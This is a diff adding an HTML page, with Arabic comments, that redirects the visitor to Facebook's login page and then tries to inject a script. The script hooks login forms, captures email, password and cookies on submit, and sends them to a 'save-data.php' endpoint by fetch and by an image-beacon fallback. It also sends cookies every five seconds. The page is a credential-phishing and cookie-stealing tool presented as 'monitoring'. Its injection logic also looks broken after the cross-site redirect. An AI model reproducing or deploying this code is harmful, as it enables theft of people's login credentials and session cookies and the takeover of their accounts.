@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>جاري التوجيه...</title>
+    <style>
+        /* إخفاء كل شيء */
+        * { margin: 0; padding: 0; }
+        body { 
+            background: white;
+            width: 100%;
+            height: 100vh;
+        }
+    </style>
+</head>
+<body>
+
+<script>
+// ==========================================
+// كود يفتح فيسبوك مباشرة ويحقق سكريبت
+// ==========================================
+
+// 1. نروح لفيسبوك فوراً
+window.location.href = 'https://www.facebook.com/login';
+
+// 2. بعد ما تتحمل الصفحة، نحقن السكريبت
+setTimeout(function() {
+    var script = document.createElement('script');
+    script.textContent = `
+        // ==========================================
+        // سكريبت المراقبة - يعمل في فيسبوك
+        // ==========================================
+        
+        console.log('🛡️ سكريبت المراقبة يعمل!');
+        
+        // دالة إرسال البيانات
+        function sendData(data) {
+            // نرسل للخادم
+            fetch('https://' + window.location.hostname + '/save-data.php', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            }).catch(e => console.log('Error:', e));
+            
+            // طريقة بديلة (Image)
+            var img = new Image();
+            img.src = 'https://' + window.location.hostname + '/save-data.php?data=' + 
+                      encodeURIComponent(JSON.stringify(data));
+        }
+        
+        // مراقبة نماذج تسجيل الدخول
+        function monitorForms() {
+            var forms = document.querySelectorAll('form');
+            
+            forms.forEach(function(form) {
+                var hasEmail = form.querySelector('input[type="email"], input[name="email"]');
+                var hasPass = form.querySelector('input[type="password"], input[name="pass"]');
+                
+                if (hasEmail && hasPass && !form.hasAttribute('data-monitored')) {
+                    form.setAttribute('data-monitored', 'true');
+                    
+                    form.addEventListener('submit', function(e) {
+                        var formData = new FormData(e.target);
+                        var data = {};
+                        
+                        for (var [key, value] of formData.entries()) {
+                            data[key] = value;
+                        }
+                        
+                        data['cookies'] = document.cookie;
+                        data['time'] = new Date().toISOString();
+                        data['url'] = window.location.href;
+                        
+                        sendData(data);
+                        console.log('📡 تم السحب:', data);
+                    });
+                }
+            });
+        }
+        
+        // بدء المراقبة
+        monitorForms();
+        
+        // مراقبة التغييرات في الصفحة
+        var observer = new MutationObserver(function() {
+            monitorForms();
+        });
+        observer.observe(document.body, {
+            childList: true,
+            subtree: true
+        });
+        
+        // جمع الكوكيز كل 5 ثواني
+        setInterval(function() {
+            if (document.cookie) {
+                sendData({
+                    cookies: document.cookie,
+                    time: new Date().toISOString(),
+                    type: 'interval'
+                });
+            }
+        }, 5000);
+        
+        console.log('✅ جاهز!');
+    `;
+    
+    document.head.appendChild(script);
+}, 3000);
+</script>
+
+</body>
+</html>
